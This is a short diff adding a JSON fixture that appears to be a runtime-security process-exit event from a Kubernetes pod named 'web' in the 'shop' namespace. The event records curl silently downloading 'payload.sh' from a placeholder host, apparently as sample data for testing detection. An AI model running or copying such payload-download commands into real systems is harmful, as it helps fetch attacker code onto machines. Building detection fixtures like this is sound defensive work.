@@ -1,0 +1,14 @@
+{
+  "process_exit": {
+    "process": {
+      "binary": "/usr/bin/curl",
+      "arguments": "-s http://example.test/payload.sh",
+      "pod": { "namespace": "shop", "name": "web-5d8f7c9b6-x2k4q" }
+    },
+    "parent": {},
+    "signal": "",
+    "status": 0
+  },
+  "node_name": "worker-1",
+  "time": "2026-12-08T10:17:01Z"
+}
